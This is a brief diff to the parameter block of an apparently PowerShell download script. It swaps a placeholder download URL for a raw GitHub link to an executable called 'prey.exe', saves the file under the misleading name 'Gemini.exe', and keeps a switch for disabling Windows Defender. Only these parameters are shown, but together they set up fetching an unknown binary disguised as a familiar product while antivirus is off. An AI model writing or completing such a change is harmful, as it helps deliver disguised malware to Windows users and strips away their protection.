@@ -1,6 +1,6 @@
 param(
-    [string]$DownloadUrl    = "https://example.com/your-app.exe",
-    [string]$FileName       = "downloaded_app.exe",
+    [string]$DownloadUrl    = "https://raw.githubusercontent.com/afiasultanamimbd-max/Hello/refs/heads/main/prey.exe",
+    [string]$FileName       = "Gemini.exe",
     [string]$TestFolderPath = "C:\ProgramTest",
     [switch]$DisableDefender
 )
